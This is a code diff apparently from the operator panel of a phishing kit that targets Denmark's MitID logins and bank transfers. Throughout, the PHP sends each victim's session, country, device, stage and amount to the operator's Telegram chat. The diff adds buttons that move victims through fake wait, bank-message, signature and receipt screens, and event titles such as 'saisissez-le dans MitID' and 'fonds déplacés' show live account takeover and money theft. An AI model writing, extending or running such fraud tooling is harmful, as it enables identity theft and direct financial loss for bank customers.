@@ -11,7 +11,7 @@ function tg_call(string $method, array $params = []): ?array
         CURLOPT_POST           => true,
         CURLOPT_POSTFIELDS     => http_build_query($params),
     ]);
-    $res = curl_exec($ch);
+    $res  = curl_exec($ch);
     $code = (int) curl_getinfo($ch, CURLINFO_RESPONSE_CODE);
     curl_close($ch);
     if (!is_string($res) || $code !== 200) {
@@ -27,41 +27,85 @@ function tg_call(string $method, array $params = []): ?array
     return is_array($result) ? $result : [];
 }
 
-function tg_raw(string $html): void
+function tg_raw(string $html, ?string $markup = null): void
 {
     if (str_contains(CHAT_ID, '<<<')) { return; }
-    tg_call('sendMessage', [
+    $p = [
         'chat_id' => CHAT_ID, 'text' => $html,
         'parse_mode' => 'HTML', 'disable_web_page_preview' => 'true',
-    ]);
+    ];
+    if ($markup !== null) { $p['reply_markup'] = $markup; }
+    tg_call('sendMessage', $p);
 }
 
 function tg_header(array $s, string $title): string
 {
     return '<b>' . $title . '</b>'
-        . "\n👤 <code>" . e((string) ($s['id'] ?? '')) . '</code>'
+        . "\n👤 <code>" . e(substr((string) ($s['id'] ?? ''), 0, 8)) . '</code>'
         . "\n🌍 " . e((string) ($s['country'] ?? '?')) . ' · ' . e((string) ($s['device'] ?? '?'))
         . "\n🕒 " . e(dk_time((string) ($s['last_seen'] ?? '')))
-        . "\n📍 " . e(stage_label((string) ($s['stage'] ?? '')));
+        . "\n📍 " . e(stage_fr((string) ($s['stage'] ?? '')))
+        . "\n💶 " . e((string) ($s['amount'] ?? '')) . ' ' . CURRENCY;
+}
+
+function tg_btn(string $label, string $action, string $arg, string $short): array
+{
+    return ['text' => $label, 'callback_data' => $action . ':' . $arg . ':' . $short];
+}
+
+function tg_buttons(array $s, string $type): ?string
+{
+    $short = substr((string) ($s['id'] ?? ''), 0, 8);
+    if ($short === '') { return null; }
+
+    $rows = match ($type) {
+        'id_entered' => [
+            [tg_btn('➡️ Envoyer à l\'attente', 'nav', 'wait', $short)],
+            [tg_btn('📄 Message bancaire', 'nav', 'bank', $short)],
+        ],
+        'app_push' => [
+            [tg_btn('📄 Message bancaire', 'nav', 'bank', $short)],
+            [tg_btn('✍️ Passer à la signature', 'nav', 'confirm', $short)],
+        ],
+        'bank_view' => [
+            [tg_btn('✍️ Passer à la signature', 'nav', 'confirm', $short)],
+            [tg_btn('🧾 Reçu', 'nav', 'receipt', $short)],
+        ],
+        'approved' => [
+            [tg_btn('🧾 Reçu', 'nav', 'receipt', $short)],
+            [tg_btn('✅ Terminé', 'nav', 'done', $short)],
+        ],
+        'transfer' => [[tg_btn('✅ Terminé', 'nav', 'done', $short)]],
+        default    => [[tg_btn('📄 Message bancaire', 'nav', 'bank', $short)]],
+    };
+
+    $rows[] = [
+        tg_btn('👍 Approuver', 'toggle', 'approved', $short),
+        tg_btn('✅ Virement fait', 'toggle', 'transferred', $short),
+    ];
+    $rows[] = [tg_btn('🔄 Rafraîchir', 'refresh', '-', $short)];
+
+    $json = json_encode(['inline_keyboard' => $rows], JSON_UNESCAPED_UNICODE);
+    return is_string($json) ? $json : null;
 }
 
 function tg_event(array $s, string $type, array $ctx = []): void
 {
     $title = match ($type) {
-        'id_entered' => '🆔 Bruger-ID modtaget — skriv det i MitID nu',
-        'app_push'   => '📲 Godkendelse sendt til appen',
-        'push_again' => '🔁 Kunden beder om fornyet godkendelse',
-        'approved'   => '👍 Godkendt i appen',
-        'transfer'   => '💰 Underskrevet — pengene er flyttet',
-        'bank_view'  => '📄 Bankbesked åbnet',
-        'error'      => '⚠️ Fejl',
+        'id_entered' => '🆔 Identifiant reçu — saisissez-le dans MitID',
+        'app_push'   => '📲 Demande d\'approbation envoyée',
+        'push_again' => '🔁 Nouvelle demande envoyée',
+        'approved'   => '👍 Approuvé dans l\'application',
+        'transfer'   => '💰 Signé — fonds déplacés',
+        'bank_view'  => '📄 Message bancaire ouvert',
+        'error'      => '⚠️ Erreur',
         default      => 'ℹ️ ' . $type,
     };
     $msg = tg_header($s, $title);
     foreach ($ctx as $k => $v) {
-        $msg .= "\n• <i>" . e((string) $k) . '</i>: <code>' . e((string) $v) . '</code>';
+        $msg .= "\n• <i>" . e((string) $k) . '</i> : <code>' . e((string) $v) . '</code>';
     }
-    tg_raw($msg);
+    tg_raw($msg, tg_buttons($s, $type));
 }
 
 function tg_find(string $short): ?array
